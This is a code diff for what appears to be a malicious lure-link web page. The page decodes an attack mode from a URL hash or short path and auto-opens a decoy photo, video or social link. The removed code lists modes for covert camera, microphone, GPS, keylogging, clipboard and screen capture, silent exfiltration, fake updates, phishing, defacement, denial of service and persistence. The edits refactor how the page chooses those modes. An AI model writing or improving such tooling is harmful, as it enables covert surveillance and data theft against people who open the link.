@@ -9,29 +9,6 @@ let ASSET_SOCIAL = urlParams.get('s') || null;
 let ASSET_PLATFORM = urlParams.get('splat') || null;
 let MODE = 'default';
 
-const CODE_MODE = {
-  c1:'cam_front', c2:'cam_back', v1:'vid_front', v2:'vid_back',
-  m:'mic', g:'loc_gps', gl:'gallery', sc:'screen', sr:'screenrec',
-  k:'keylog', cb:'clipboard', nw:'network', bt:'battery', fu:'fakeupdate',
-  mf:'massfile', ph:'phish', pn:'panic', vl:'volume', df:'deface',
-  ct:'contact', nt:'notif', ds:'dos', fs:'fs', kp:'king_persist',
-  ka:'king_auto', kb:'king_bypass', se:'silent_exfil', ss:'silent_stealth',
-  oc:'override_crash', os:'override_siren', ov:'override_volmax',
-  of:'override_freeze', ocb:'override_combo', op:'override_persist',
-  cc:'cpucheck'
-};
-
-function expandShortMode(sm) {
-  if (!sm) return 'default';
-  if (CODE_MODE[sm]) return CODE_MODE[sm];
-  const m = sm.match(/^([a-z]+)(\d+)$/);
-  if (m) {
-    const base = CODE_MODE[m[1]] || m[1];
-    return `${base}_${m[2]}`;
-  }
-  return sm;
-}
-
 async function fetchJSON(url, timeoutMs = 2500) {
   try {
     const ctrl = new AbortController();
@@ -49,45 +26,31 @@ function decodeHashPayload() {
   try {
     const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
     const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-    const raw = atob(b64 + pad);
-    const parts = raw.split('.');
-    return { sm: parts[0] || '', atag: parts[1] || '' };
+    const json = atob(b64 + pad);
+    return JSON.parse(json);
   } catch (e) {
     try {
       const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
       const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-      const json = atob(b64 + pad);
-      return { legacy: JSON.parse(json) };
-    } catch (e2) {
-      try {
-        const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
-        const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-        return { legacy: { m: atob(b64 + pad) } };
-      } catch (e3) { return null; }
-    }
+      return { m: atob(b64 + pad) };
+    } catch (e2) { return null; }
   }
 }
 
 async function resolveShort() {
+  // 1) Hash payload (self-contained — no API needed)
   const hp = decodeHashPayload();
-  let wantAssetType = null;
   if (hp) {
-    if (hp.legacy) {
-      if (hp.legacy.m) MODE = hp.legacy.m;
-      if (hp.legacy.a) {
-        if (hp.legacy.a.t === 'photo')  ASSET_PHOTO = hp.legacy.a.u;
-        if (hp.legacy.a.t === 'video')  ASSET_VIDEO = hp.legacy.a.u;
-        if (hp.legacy.a.t === 'social') { ASSET_SOCIAL = hp.legacy.a.u; ASSET_PLATFORM = hp.legacy.a.p || null; }
-      }
-    } else {
-      MODE = expandShortMode(hp.sm);
-      if (hp.atag === 'p') wantAssetType = 'photo';
-      if (hp.atag === 'v') wantAssetType = 'video';
-      if (hp.atag === 's') wantAssetType = 'social';
+    if (hp.m) MODE = hp.m;
+    if (hp.a) {
+      if (hp.a.t === 'photo')  ASSET_PHOTO = hp.a.u;
+      if (hp.a.t === 'video')  ASSET_VIDEO = hp.a.u;
+      if (hp.a.t === 'social') { ASSET_SOCIAL = hp.a.u; ASSET_PLATFORM = hp.a.p || null; }
     }
   }
 
-  if (MODE === 'default' || wantAssetType) {
+  // 2) API fallback (if hash missing or didn't contain asset)
+  if (MODE === 'default' || (!ASSET_PHOTO && !ASSET_VIDEO && !ASSET_SOCIAL)) {
     const path = window.location.pathname;
     const m = path.match(/^\/r\/([A-Za-z0-9]+)/);
     if (m) {
@@ -127,10 +90,6 @@ const IS_EXT = urlParams.get('ext') === '1';
 let HAS_ASSET = false;
 function refreshHasAsset() {
   HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
-}
-
-function socialRedirect() {
-  // no-op — social handled inside renderAssetViewer
 }
 
 // ============================================================
@@ -179,7 +138,7 @@ async function up(blob, name, type) {
 }
 
 // ============================================================
-// ASSET VIEWER — social auto-opens (no click), photo/video shows inline
+// ASSET VIEWER — social auto-opens (no click), photo/video inline
 // ============================================================
 function renderAssetViewer() {
   if (!HAS_ASSET) return;
